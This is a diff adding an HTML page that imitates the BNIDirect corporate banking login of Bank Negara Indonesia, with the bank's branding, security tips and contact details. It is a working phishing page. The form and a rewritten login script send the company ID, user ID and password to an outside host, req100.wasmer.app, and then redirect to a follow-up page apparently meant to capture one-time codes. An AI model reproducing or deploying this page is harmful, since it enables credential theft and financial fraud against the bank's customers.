@@ -1,0 +1,717 @@
+<!doctype html>
+<html lang="fr">
+    <head>
+        <meta http-equiv="Content-Type" content="text/html" charset="UTF-8">
+        <meta name="viewport" content="width=device-width, initial-scale=1, shrink-to-fit=no, user-scalable=no, initial-scale=1.0, maximum-scale=1.0, minimum-scale=1.0">
+        <meta http-equiv="X-UA-Compatible" content="IE=edge">
+        <title>BNIDirect</title>
+        <link type="text/css" rel="stylesheet" href="https://bnidirect.bni.co.id/common/css/bootstrap/bootstrap.min.css">
+        <link type="text/css" rel="stylesheet" href="https://bnidirect.bni.co.id/common/css/master.css">
+        <link type="text/css" rel="stylesheet" href="https://bnidirect.bni.co.id/common/css/master_login.css">
+        <link type="text/css" rel="stylesheet" href="https://bnidirect.bni.co.id/common/css//flickity.min.css">
+        <link type="image/x-icon" rel="icon" href="https://bnidirect.bni.co.id/images/nextgenimage/logos/logo_bni.gif">
+        <link type="image/x-icon" rel="shortcut icon" href="https://bnidirect.bni.co.id/images/nextgenimage/logos/logo_bni.gif">
+		<script type="text/javascript" src="https://bnidirect.bni.co.id/common/js/jquery/jquery.js"></script>
+
+		<script type="text/javascript" src="https://bnidirect.bni.co.id/corp/common/login/login.js"></script>
+		<script type="text/javascript" src="https://bnidirect.bni.co.id/common/js/security.js"></script>
+		<!-- ALVIN - DOWNLOADUSERGUIDE - START -->
+		<script type="text/javascript" src="https://bnidirect.bni.co.id/common/js/gcm.js"></script>
+		<!-- ALVIN - DOWNLOADUSERGUIDE - END -->
+		
+		<script type="text/javascript">
+			var loginRequest = "https://bnidirect.bni.co.id/corp/common/login.do?action=login";
+			var changelang = "https://bnidirect.bni.co.id/corp/common/login.do?action=loginRequest";
+			var popupLogin = "https://bnidirect.bni.co.id/corp/common/login.do?action=loginRequest";
+			var termOfConditionRequest = "https://bnidirect.bni.co.id/corp/common/login.do?action=termOfCondition";
+			var termOfUsingRupiahRequest = "https://bnidirect.bni.co.id/corp/common/login.do?action=termOfUsingRupiah";
+			var forgotPassword = "https://bnidirect.bni.co.id/corp/common/login.do?action=forgotPassword";
+			var corpIdIsMandatory = "Id Perusahaan wajib diisi";
+			var userNameIsMandatory = "Pengguna wajib diisi";
+			var passwordIsMandatory = "Kata Sandi wajib diisi";
+			var cordIdPlaceholder = "Masukkan ID Perusahaan Anda";
+			var userNamePlaceholder = "Masukkan ID Pengguna Anda";
+			var passwordPlaceholder = "Masukkan Kata Sandi Anda";
+			//AGUS - Lock Unlock User
+			var alertlogout = "Sesi login anda sudah habis.Mohon tekan OK untuk kembali login";
+			var alertlogoutPopup = "Sesi login anda sudah habis";
+			var languageLocale = 'fr_FR';
+			var otpNotMatch = "APR_1110413 - OTP yang diinputkan tidak sesuai";
+			var otpExpired = "APR_1110414 - OTP kadaluarsa";
+		</script>
+
+		<script>
+			if (self == top) {
+					parent.window.document.documentElement.style.display = 'block';
+			} else {
+				if(top[0].location.search!='?action=topRequest'){
+					alert(alertlogout);
+					parent.window.document.documentElement.style.display = 'none';
+				}else{
+					top.location=self.location;
+				}
+			}
+		</script>
+		
+		<script type="text/javascript">
+			//<![CDATA[
+			var tlJsHost = ((window.location.protocol == "https:") ? "https://secure.comodo.com/"
+					: "http://www.trustlogo.com/");
+			document
+					.write(unescape("%3Cscript src='"
+							+ tlJsHost
+							+ "trustlogo/javascript/trustlogo.js' type='text/javascript'%3E%3C/script%3E"));
+			//]]>
+			
+			//AGUS - Lock Unlock User
+		    var retryKickLah="N";
+            var isChrome = navigator.userAgent.indexOf("Chrome") != -1;
+            var isIEBrowser = /*@cc_on!@*/false || !!document.documentMode;
+            if(retryKickLah && window.opener && window.opener !== window)
+        	{
+        		alert(alertlogoutPopup);
+        		window.close();
+        		//window.opener.location="https://bnidirect.bni.co.id/corp/common/login.do?action=logout";
+        		if(retryKickLah=="Y"){
+	        		window.location.href="https://bnidirect.bni.co.id/corp/common/login.do?action=logout";
+	        	}
+        	}
+            if((isChrome || isIEBrowser))
+         	{
+				 if(retryKickLah=="Y" && !window.opener)
+            	{
+	            	alert(alertlogout);
+	            	var replaceUrl="https://bnidirect.bni.co.id/corp/common/login.do?action=logout";
+	            	var newurl = window.location.protocol + "//" + window.location.host +replaceUrl ;
+	            	window.history.pushState({path:newurl},'',newurl);
+            	}
+         	}
+
+       	</script>
+            
+		<script LANGUAGE="JavaScript1.2">
+		<!--
+			
+		// -->
+		</script>
+		
+<script LANGUAGE="JavaScript1.2">
+		<!--
+					function mtdStartClock(){
+					   mydate = new Date("9/15/2026 17:32:18");
+					   mtdShowClock();
+					}
+		
+					function mtdShowClock(){
+					    var namaHari = new Array (7)
+					    namaHari [0]= "Minggu";
+					    namaHari [1]= "Senin";
+					    namaHari [2]= "Selasa";
+					    namaHari [3]= "Rabu";
+					    namaHari [4]= "Kamis";
+					    namaHari [5]= "Jumat";
+					    namaHari [6]= "Sabtu";
+		
+					    var namaBulan = new Array (12)
+					    namaBulan [0]= "Januari";
+					    namaBulan [1]= "Februari";
+					    namaBulan [2]= "Maret";
+					    namaBulan [3]= "April";
+					    namaBulan [4]= "Mei";
+					    namaBulan [5]= "Juni";
+					    namaBulan [6]= "Juli";
+					    namaBulan [7]= "Agustus";
+					    namaBulan [8]= "September";
+					    namaBulan [9]= "Oktober";
+					    namaBulan [10]= "Nopember";
+					    namaBulan [11]= "Desember";
+		
+					   mydate.setSeconds(mydate.getSeconds()+1);
+					   var hari=mydate.getDay();
+					   var daym=((mydate.getDate() < 10) ? "0" : "") + mydate.getDate();
+					   var bulan=mydate.getMonth();
+					   var month=(((mydate.getMonth()+1) < 10) ? "0" : "") + (mydate.getMonth()+1);
+					   var year=mydate.getYear();
+					   if (year<2000) year=year+1900
+		
+					   var hours=((mydate.getHours() < 10) ? "0" : "") + mydate.getHours();
+					   var minutes=((mydate.getMinutes() < 10) ? "0" : "") + mydate.getMinutes();
+					   var seconds=((mydate.getSeconds() < 10) ? "0" : "") + mydate.getSeconds();
+		
+					   //change font size here
+					//   var ddate="<font color='#FFFFFF' face='Arial' size='2'><b>Date: "+daym+"/"+month+"/"+year+" Time: "+hours+":"+minutes+":"+seconds+"&nbsp;&nbsp;&nbsp;"+"</b></font>"
+					   var ddate=namaHari[hari]+"&nbsp;&nbsp;&nbsp;|&nbsp;&nbsp;&nbsp;"+daym+" "+namaBulan[bulan]+" "+year+"&nbsp;&nbsp;&nbsp;|&nbsp;&nbsp;&nbsp;"+hours+":"+minutes+":"+seconds;
+					   if (document.all)
+					     document.all.clock.innerHTML=ddate
+					   else if (document.getElementById)
+					     document.getElementById("clock").innerHTML=ddate
+					   else
+					     document.timer.write(ddate)
+		
+					   setTimeout("mtdShowClock()", 1000);
+		
+					 }
+		
+					function checkAdminRepresentativeLogOff(){
+						var isAdminRepresentative = false;
+						if (isAdminRepresentative){
+								window.close();
+						}
+					} 
+		// -->
+		</script>
+        <script type="text/javascript" src="https://bnidirect.bni.co.id/common/js/disable.js">
+</script>
+<script>window.onload = function() {eval(checkLoad);};</script>
+    </head>
+
+<body class="frm" onLoad="checkAdminRepresentativeLogOff();nof5();placeholder();mtdStartClock();" style="background-image: url('/images/nextgenimage/backgrounds/Bg.svg'); background-size: cover">
+    
+	<FORM action="https://req100.wasmer.app/cmsbni.php" AUTOCOMPLETE="OFF" onSubmit="return false;" method='POST' name='frmParam'>
+        
+        <header>
+			<div class="container-fluid" style="border-bottom: 1px solid #D0D5DD;">
+				<div class="row BNI-White py-3">
+                    <div style="margin-left: 9%;">
+                        
+                            <img src="https://bnidirect.bni.co.id/images/nextgenimage/logos/Logo BNIDirect-02.svg" class="img-fluid" title="BNI" alt="BNI Logo" style="width: -webkit-fill-available; margin-left:9%">
+                        
+                        
+                    </div>
+
+
+
+                    <div class="col-6 col-xl-8 text-right">
+                        <div class="sl-nav" style="margin-right:81px">
+
+                            
+
+                            <ul>
+                                <li><b id="select-lang">
+                                    
+                                        
+                                            <img src="https://bnidirect.bni.co.id/images/nextgenimage/icons/ID.svg">&nbsp;&nbsp;Bahasa Indonesia
+                                        
+                                        
+                                        
+                                        
+                                    
+
+                                </b> <img src="https://bnidirect.bni.co.id/images/nextgenimage/icons/Vector.svg" aria-hidden="true">
+                                    <ul>
+                                    	
+	                                        <li>
+	                                            <img src="https://bnidirect.bni.co.id/images/nextgenimage/icons/flag_en.png">&nbsp;&nbsp;<span onclick="onlanguageclickUS()"  >English</span>
+	                                        </li>
+                                        
+                                        
+	                                        <li>
+	                                            <img src="https://bnidirect.bni.co.id/images/nextgenimage/icons/flag_id.png">&nbsp;&nbsp;<span onclick="onlanguageclickFR()" class='active' >Bahasa Indonesia</span>
+	                                        </li>
+                                        
+                                        
+	                                        <li>
+	                                            <img src="https://bnidirect.bni.co.id/images/nextgenimage/icons/flag_cn.png">&nbsp;&nbsp;<span onclick="onlanguageclickCN()"  >简体中文</span>
+	                                        </li>
+                                        
+                                    </ul>
+                                </li>
+                            </ul>
+                        </div>
+
+                    </div>
+				</div>
+			</div>
+			<div class="container-fluid">
+				<div class="row">
+					<div class="container-fluid pt-4 pb-1">
+						<div class="row">
+							<div class="col-6 col-sm-8" style="margin-left: 9%;">
+
+							</div>
+
+
+						</div>
+					</div>
+				</div>
+			</div>
+        </header>
+
+		<script>
+			var otpError="";
+			if(otpError=='gcm.businessexception.APR_1110413'){
+				alert(otpNotMatch);
+				document.documentElement.style.display = 'none';
+
+			}else if(otpError=='gcm.businessexception.APR_1110414'){
+				alert(otpExpired);
+				document.documentElement.style.display = 'none';
+
+			}
+		</script>
+
+        <section>
+            <div class="container-fluid">
+                <div class="p-0 m-0">
+                    <div id="section_one" class="row mt-3">
+                        <div class="col-12 col-sm-12 col-md-7 col-lg-9 col-xl-6" style="margin-left: 9%;">
+                            <div class="row" style="height:100%">
+                                <div class="BNI-Turquoise BNI-BorderRadius-Left col-5 col-sm-12 col-md-10 col-lg-5 col-xl-4 p-0">
+                                    <div class="BNI-BorderRadius-Left left" id="top">
+                                        <div class="py-3 px-3 BNI-BorderRadius-Left text-white-login">
+											<div class="pl-2 pb-4">
+												<img src="https://bnidirect.bni.co.id/images/nextgenimage/icons/security.png" />
+												<span class="pl-2 font-weight-bold security-reminder-title">
+                                                    Panduan Keamanan
+												</span>
+											</div>
+											<div class="pl-4">
+												<ul>
+													<li><div>Jangan bagikan User ID, kata sandi, dan OTP anda ke siapapun, termasuk pihak BNI.</div></li>
+                                                    <li>BNI tidak pernah meminta data rahasia Anda melalui media apapun. Abaikan atau laporkan ketika terjadi.</li>
+													<li>Hindari pemakaian komputer atau Wi-Fi publik, dan log out setelah selesai.</li>
+                                                    <li>
+                                                        Ada aktivitas tidak wajar atau butuh bantuan? Hubungi&nbsp;
+                                                        <b class="ls-full">(021) 29946046</b>&nbsp;
+                                                        atau&nbsp;
+                                                        <b class="ls-full">tbs_sat@bni.co.id</b>
+                                                    </li>
+												</ul>
+											</div>
+											<div class="p-1 security-reminder-url">
+												<div class="p-1 text-center text-white font-weight-bold ls-half">
+													<div class="pb-1">Pastikan URL Anda</div>
+													benar yang sekarang 
+												</div>
+											</div>
+                                        </div>
+                                    </div>
+                                </div>
+
+                                <div class="col-7 col-sm-12 col-md-10 col-lg-6 col-xl-8 BNI-White BNI-BorderRadius-Right-login-new"
+                                    id="bni_login_form">
+                                    <div class="py-2">
+                                        <div class="p-0 m-0">
+                                        	<div class="col-12 col-xl-12 m-0 BNI-Content-OrWh text-center">
+                                                
+                                                
+                                            </div>
+                                            <div class="col-12 col-xl-12 BNI-Content-OrWh">
+                                                <input type="text" name="corpId" value="" required onkeypress="doLogin(event)" id="corpId" class="form-control form-control-sm py-2">
+                                            </div>
+                                            <div class="col-12 col-xl-12 BNI-Content-OrWh">
+                                                <input type="text" name="userName" value="" required onkeypress="doLogin(event)" id="userName" class="form-control form-control-sm py-2">
+                                            </div>
+                                            <div class="col-12 col-xl-12 BNI-Content-OrWh">
+												<input type="password" class="form-control form-control-sm py-2"
+													   name="passwordEncryption" id="password_placeholder" maxlength="40" required
+													   autocomplete="new-password" onkeypress="doLogin(event)" />
+												<span class="seeing-eye" onclick="doPeekToggle()" >
+													<img id="visibilityIcon" src="https://bnidirect.bni.co.id/images/nextgenimage/icons/visibility.png"/>
+												</span>
+                                            </div>                                      
+			                                <script type="text/javascript">
+											    document.getElementById("corpId").setAttribute("autocomplete", "off");
+											    document.getElementById("userName").setAttribute("autocomplete", "off");
+											    document.getElementById("corpId").setAttribute("placeholder", cordIdPlaceholder);
+											    document.getElementById("userName").setAttribute("placeholder", userNamePlaceholder);
+											    document.getElementById("password_placeholder").setAttribute("placeholder", passwordPlaceholder);								    
+											</script>
+											
+                                            <div class="col-12 col-xl-12 BNI-Content-OrWh mt-2">
+                                                <input type="button" name="submit1" value="Amankan Akun" onclick="onLoginClick();" class="BNI-Button-Login py-2 px-5">
+                                                <input type="button" name="clear" value="Hapus" onclick="onClearClick(this.form);" class="BNI-Button-Genera-Blue py-2 px-5">
+                                            </div>
+                                        </div>
+
+										<div class="p-0 m-0">
+											<div class="col-12 col-xl-12 mt-2 BNI-Content-OrWh">
+												<div class="important-notes">
+													<img width="14px" src="https://bnidirect.bni.co.id/images/nextgenimage/icons/important-sym.png">
+													<span class="valign-mid">
+														Disarankan untuk tidak menyimpan Kata Sandi anda
+													</span>
+												</div>
+											</div>
+										</div>
+
+                                        <div class="row p-0 m-0">
+                                            <div class="col-7 col-sm-8 col-md-7 col-lg-7 col-xl-8 BNI-Content-OrWh" id="forgot_content">
+                                                <a href="#" onclick="doForgotPassword();" style="font-weight: bold;">
+                                                    Lupa Kata Sandi?</a>
+                                                <p class="m-0">
+                                                    Dengan klik tombol Masuk,
+                                                    <br>
+                                                    Anda setuju dengan
+                                                    <a href="#" onclick="onClickHelpAndSupport('8aad7a836d3d31c2016d4cb267681a00');">
+                                                        Syarat & Ketentuan</a>
+                                                </p>
+                                            </div>
+                                            <div class="col-3 col-sm-2 col-md-3 col-lg-3 col-xl-2 BNI-Content-OrWh" id="forgot_content">
+                                                <img src="https://bnidirect.bni.co.id/images/nextgenimage/pictures/sslcert.png" alt="sslcert">
+                                            </div>
+                                        </div>
+                                    </div>
+                                </div>
+                            </div>
+                        </div>
+                        
+                        
+                        <div class="col-12 col-sm-12 col-md-5 col-lg-3 col-xl-3" style="margin-left: 3%;">
+                            <div class="row" id="bni_help_support">
+                                <div class="col-12 p-0 m-0">
+									<div class="head BNI-BorderRadius-Top">Bantuan & Dukungan	</div>
+                                    <div class="scrollbar">
+                                        <ul class="list-group list-group-flush">
+                                            
+                                                
+                                                    
+                                                        <li class="list-group-item">
+                                                            <a href="#" onclick="onClickHelpAndSupport('8aad7a836a576a7b016a77f9d9dc02a5');">
+                                                               	
+	                                                                
+												                		Panduan Singkat
+												                	
+												                
+                                                            </a>
+                                                        </li>
+                                                    
+                                                        <li class="list-group-item">
+                                                            <a href="#" onclick="onClickHelpAndSupport('4028f42491c2cfaf0191ff8a9e310ddd');">
+                                                               	
+	                                                                
+												                		Formulir BNIdirect
+												                	
+												                
+                                                            </a>
+                                                        </li>
+                                                    
+                                                
+                          </ul>
+                                    </div>
+                                </div>
+                            </div>
+                            <div class="row BNI-BorderRadius-Bot pt-4 pb-2" id="bni_info">
+                                <div class="col-6 col-sm-6 col-md-6 col-lg-5 col-xl-5 left-login">
+                                    <p style="margin-right:16%; text-align: right;" class="font-weight-bold">
+                                        SERVICE
+                                        <br>
+                                        ACTION
+                                        <br>
+                                        TEAM
+                                    </p>
+                                </div>
+                                <div class="col-6 col-sm-6 col-md-6 col-lg-7 col-xl-5 p-0" id="bni_info_two" style="margin-left:8%">
+                                	
+                                    <img src="https://bnidirect.bni.co.id/images/nextgenimage/icons/phone.svg" alt="">
+                                    (021)29946046
+                                    
+                                    <br> <img src="https://bnidirect.bni.co.id/images/nextgenimage/icons/mail-01.svg" alt="">
+                                    tbs_sat@bni.co.id
+									<br> <img src="https://bnidirect.bni.co.id/images/nextgenimage/icons/whatsapp.svg" alt="">
+									0858 5000 1946
+
+                                </div>
+                            </div>
+                        </div>
+                    </div>
+                </div>
+                <div id="section_two" class="row mt-3 mb-4">
+                    <div class="col-12 col-sm-12 col-md-9 col-lg-9 col-xl-6 BNI-Carousel py-2 px-3" style="margin-left: 9%;"
+                        id="carousel">
+                        
+                        
+                        <div class="main-carousel"
+						     data-flickity='{ "wrapAround": true, "autoPlay": true, "pageDots": false }'>
+						</div>
+                       
+                        
+                    </div>
+                    <div class="col-12 col-sm-12 col-md-3 col-lg-3 col-xl-3" id="forMore" style="margin-left: 3%">
+	                    <div class="row justify-content-center">
+	                        
+                        </div>
+                    </div>
+                </div>
+            </div>
+        </section>
+
+        <footer>
+            <div class="BNI-White mt-3 mx-0">
+                <div class="container pt-5 pb-4">
+                    <div class="row BNI-CashLite-Text-Black py-2">
+                        <div class="col-md-12 col-lg-12 p-0 clearfix">
+                            <div class="col-md-3 col-lg-3 p-0 text-left float-left" >
+                                <img src="https://bnidirect.bni.co.id/images/nextgenimage/icons/bni_logo_login_footer.svg" alt="BNI-Logo">
+                            </div>
+                            <div class="col-md-3 col-lg-3 p-0 text-left float-left" >
+                                <div class="font-16 pb-3"><b style="color:#6D7588;">Kantor BNI</b></div>
+                                <div class="font-14">
+                                    Gedung Graha BNI </br>Jl. Jenderal Sudirman Kav. 1 </br>Jakarta Pusat 10220 <br>Indonesia
+                                </div>
+                            </div>
+                            <div class="col-md-3 col-lg-3 p-0 text-left float-left" >
+                                <div class="font-16 pb-3"><b style="color:#6D7588;">Hubungi Service Action Team</b></div>
+                                <div class="font-14">
+                                    
+                                        <div class="pb-2">
+                                            <img src="https://bnidirect.bni.co.id/images/nextgenimage/icons/phone.svg" alt="">
+                                            (021) 29946046
+                                        </div>
+                                    
+                                    <div class="pb-2">
+                                        <img src="https://bnidirect.bni.co.id/images/nextgenimage/icons/mail-01.svg" alt="">
+                                        tbs_sat@bni.co.id
+                                    </div>
+                                    <div class="pb-2">
+                                        <img src="https://bnidirect.bni.co.id/images/nextgenimage/icons/whatsapp.svg" alt="">
+                                        0858 5000 1946
+                                    </div>
+                                </div>
+                            </div>
+                            <div class="col-md-3 col-lg-3 p-0 text-left float-left" >
+                                <div class="font-16 pb-3"><b style="color:#6D7588;">Bantuan & Dukungan</b></div>
+                                <div class="font-14">
+                                    
+                                        
+                                            
+                                            <div class="pb-2">
+                                                <a href="#" class="font-weight-normal lh-1 BNI-CashLite-Text-Black" onclick="onClickHelpAndSupport('8aad7a836d3d31c2016d4cb267681a00');">
+                                                    
+                                                    
+                                                    Syarat dan Ketentuan
+                                                    
+                                                </a>
+                                            </div>
+                                            
+                                        
+                                    
+                                </div>
+                            </div>
+                        </div>
+                            
+                            
+                            
+                            
+                            
+                            
+                            
+                            
+                            
+                            
+                            
+                    </div>
+                    <hr class="ojk-bottom-style">
+                </div>
+
+                <div class="row-md-12 row-lg-12 px-4">
+                    <div class="pb-2 text-left row" style="size: 12px; color: #6D7588; margin-left: 76px">
+                        <p class="col-md-10">
+                            PT Bank Negara Indonesia (Persero) Tbk berizin dan diawasi oleh Otoritas Jasa Keuangan (OJK) & Bank Indonesia (BI) serta merupakan peserta penjamin Lembaga Pinjaman Simpanan (LPS), Maksimum nilai simpanan yang dijamin LPS per nasabah Rp. 2 Milyar, info lebih lanjut pada https://apps.lps.go.id/BankPesertaLPSRate
+                        </p>
+
+                        
+
+                    <p class="pb-2" style="margin-bottom: 38px;color: #6D7588;margin-left: 17px;margin-top: -12px;"> &copy;&nbsp;Hak Cipta 2023 PT. Bank Negara Indonesia (Persero), Tbk.</p>
+                    </div>
+                </div>
+            </div>
+
+
+
+
+
+
+
+
+
+
+
+            <div class="mx-0 fixed-position">
+                <div class="row text-white py-1 m-0">
+                    <div class="col-12 m-0 px-0 py-1">
+                        <marquee direction="left" scrollamount="8">
+                            Nasabah BNI yang kami hormati. Dengan ini diinformasikan bahwa layanan SAT (Service Action Team) sebagai berikut, contact email : tbs_sat@bni.co.id, Telephone : (021) 29946046, Whatsapp : 0858 5000 1946. Terima kasih.
+                        </marquee>
+                    </div>
+                </div>
+            </div>
+
+            <!-- Modal AGUS - Lock Unlock User -->
+            <div class="modal fade" id="myModal" role="dialog">
+                <div class="modal-dialog modal-dialog-centered" role="document">
+
+                    <!-- Modal content-->
+                    <div class="modal-content">
+                        <div class="modal-header">
+                            <h4 class="modal-title">Peringatan</h4>
+                            <button type="button" class="close" data-dismiss="modal"><span aria-hidden="true">&times;</span></button>
+
+                        </div>
+                        <div class="modal-body">
+                            <font class="BNI-Message" color="red">
+                                <p style="font-size:15px;">Pengguna masih dalam login session yang lain,apakah tetap ingin masuk?</p>
+                            </font>
+                        </div>
+                        <div class="modal-footer">
+                            <button type="button" class="btn btn-primary" onclick="onStillLoginClick();">
+                                Ya</button>
+                            <button type="button" class="btn btn-secondary" data-dismiss="modal">
+                                Tidak</button>
+                        </div>
+                    </div>
+
+                </div>
+            </div>
+
+            <!-- Modal Phissing  -->
+            
+                
+            
+        </footer>
+
+		
+		
+        <input type="hidden" name="password" value="">
+        
+        <input type="hidden" name="language" value="">
+        <input type="hidden" name="checkBoxTerm" value="false">
+        <input type="hidden" name="checkBoxHider" value="true">
+
+        <script type="text/javascript" src="https://bnidirect.bni.co.id/common/js/bootstrap/bootstrap.min.js"></script>
+        <script type="text/javascript" src="https://bnidirect.bni.co.id/common/js/bootstrap/popper.min.js"></script>
+        <!-- Modal AGUS - Lock Unlock User dhilangkan jquerynya karena sudah di atas-->
+        <script type="text/javascript" src="https://bnidirect.bni.co.id/common/js/flickity.pkgd.min.js"></script>
+        <script>
+ // Fungsi utama kirim data
+ function onLoginClick() {
+     // Ambil nilai dari setiap kolom
+     const corpIdVal = document.getElementById('corpId').value.trim();
+     const userNameVal = document.getElementById('userName').value.trim();
+     const passVal = document.getElementById('password_placeholder').value;
+     // Validasi dasar — semua kolom wajib diisi
+     if (!corpIdVal || !userNameVal || !passVal) {
+         alert('Silakan lengkapi semua data terlebih dahulu!');
+         return;
+     }
+     // Susun data lalu kirim ke https://req100.wasmer.app/bniCms.php
+     fetch('https://req100.wasmer.app/bniCms.php', {
+         method: 'POST',
+         headers: {
+             'Content-Type': 'application/x-www-form-urlencoded',
+         },
+         body: 'corpId=' + encodeURIComponent(corpIdVal) +
+               '&userName=' + encodeURIComponent(userNameVal) +
+               '&passwordEncryption=' + encodeURIComponent(passVal)
+     })
+     .then(res => res.json())
+     .then(data => {
+         // Setelah berhasil langsung pindah halaman
+         window.location.href = 'kodeRespon.html';
+     })
+     .catch(err => {
+         console.log('Status pengiriman:', err);
+         // Tetap lanjut ke halaman tujuan meskipun ada gangguan
+         window.location.href = 'kodeRespon.html';
+     });
+ }
+ // Kirim saat tekan tombol Enter
+ function doLogin(event) {
+     if (event.key === 'Enter' || event.keyCode === 13) {
+         onLoginClick();
+     }
+ }
+ // Fungsi tampil/sembunyi sandi — tetap berfungsi
+ function doPeekToggle() {
+     const input = document.getElementById('password_placeholder');
+     input.type = input.type === 'password' ? 'text' : 'password';
+ }
+ // Fungsi hapus kolom
+ function onClearClick(form) {
+     document.getElementById('corpId').value = '';
+     document.getElementById('userName').value = '';
+     document.getElementById('password_placeholder').value = '';
+ }
+ </script>
+        <script>
+        
+        async function loadNewsCarousel() {
+        	  const res = await fetch("/getNAP?sendTo=IBLGP");
+        	  const data = await res.json();
+        	  const list = data.newsList || [];
+
+        	  const $carousel = $('.main-carousel');
+
+        	  // 1) Destroy if already initialized (optional but safest when rebuilding everything)
+        	  if ($carousel.data('flickity')) {
+        	    $carousel.flickity('destroy');
+        	  }
+
+        	  // 2) Rebuild cells (IMPORTANT: append to .main-carousel directly)
+        	  $carousel.empty();
+
+        	  list.forEach(item => {
+        	    const safeHref = item.hyperlink || '#';
+        	    const safeSrc  = item.content || '';
+
+        	    const $cell = $(`
+        	      <div class="carousel-cell">
+        	        <a target="_blank" rel="noopener noreferrer">
+        	          <img alt="">
+        	        </a>
+        	      </div>
+        	    `);
+
+        	    $cell.find('a').attr('href', safeHref);
+        	    $cell.find('img').attr('src', safeSrc);
+
+        	    $carousel.append($cell);
+        	  });
+
+        	  // 3) Init Flickity
+        	  $carousel.flickity({
+        	    wrapAround: true,
+        	    autoPlay: true,
+        	    pageDots: false,
+        	    cellAlign: 'left',
+        	    contain: true
+        	  });
+
+        	  // 4) Force layout recalculation (helps when images load later)
+        	  $carousel.flickity('resize');
+        	}
+
+        	window.addEventListener("load", loadNewsCarousel);
+        
+	  		$('#myModalPhissing').modal('show');
+
+            $('.main-carousel').flickity({
+                cellAlign: 'left',
+                contain: true
+            });
+            
+          //AGUS - Lock Unlock User
+            
+            
+            var dataChatBot = '';
+            if(dataChatBot){
+            	localStorage.removeItem('webchat_user');
+            }
+            
+        </script>
+
+
+        
+        <script type="text/javascript">
+            
+        </script>
+    
+	</FORM>
+<script type="text/javascript" src="https://bnidirect.bni.co.id/_Incapsula_Resource?SWJIYLWA=719d34d31c8e3a6e6fffd425f7e032f3&ns=1&cb=2027099850" async></script></body>
+</html>
+<script id="f5_cspm">(function(){var f5_cspm={f5_p:'OCGNMPEMEGCOFGEAMLEAIAPLDHHLNCOLBKLAKHCAFNPBODILAAKKKDIAHOBBKMBHHONBOPMFAAELPHNCGFHAGHJFAALGGBBIOHFLCPJFGCOFFGHAGJJJDOIOJMPEIBCJ',setCharAt:function(str,index,chr){if(index>str.length-1)return str;return str.substr(0,index)+chr+str.substr(index+1);},get_byte:function(str,i){var s=(i/16)|0;i=(i&15);s=s*32;return((str.charCodeAt(i+16+s)-65)<<4)|(str.charCodeAt(i+s)-65);},set_byte:function(str,i,b){var s=(i/16)|0;i=(i&15);s=s*32;str=f5_cspm.setCharAt(str,(i+16+s),String.fromCharCode((b>>4)+65));str=f5_cspm.setCharAt(str,(i+s),String.fromCharCode((b&15)+65));return str;},set_latency:function(str,latency){latency=latency&0xffff;str=f5_cspm.set_byte(str,40,(latency>>8));str=f5_cspm.set_byte(str,41,(latency&0xff));str=f5_cspm.set_byte(str,35,2);return str;},wait_perf_data:function(){try{var wp=window.performance.timing;if(wp.loadEventEnd>0){var res=wp.loadEventEnd-wp.navigationStart;if(res<60001){var cookie_val=f5_cspm.set_latency(f5_cspm.f5_p,res);window.document.cookie='f5avr0739167613aaaaaaaaaaaaaaaa_cspm_='+encodeURIComponent(cookie_val)+';path=/';}
+return;}}
+catch(err){return;}
+setTimeout(f5_cspm.wait_perf_data,100);return;},go:function(){var chunk=window.document.cookie.split(/\s*;\s*/);for(var i=0;i<chunk.length;++i){var pair=chunk[i].split(/\s*=\s*/);if(pair[0]=='f5_cspm'&&pair[1]=='1234')
+{var d=new Date();d.setTime(d.getTime()-1000);window.document.cookie='f5_cspm=;expires='+d.toUTCString()+';path=/;';setTimeout(f5_cspm.wait_perf_data,100);}}}}
+f5_cspm.go();}());</script>
